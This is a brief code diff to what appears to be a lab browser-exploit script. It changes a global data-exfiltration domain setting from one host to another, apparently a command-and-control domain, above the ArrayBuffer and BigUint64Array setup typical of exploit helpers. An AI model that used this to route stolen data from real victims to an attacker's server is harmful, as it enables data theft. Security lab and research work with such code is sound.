@@ -1,4 +1,4 @@
-try{var __labG=(typeof globalThis!=="undefined"?globalThis:null);if(__labG)__labG.__LAB_EXFIL_DOMAIN__="gofun.club";}catch(e){}
+try{var __labG=(typeof globalThis!=="undefined"?globalThis:null);if(__labG)__labG.__LAB_EXFIL_DOMAIN__="c2.sould.me";}catch(e){}
 /* HEADERS */
 const ab = new ArrayBuffer(8);
 const u64 = new BigUint64Array(ab);
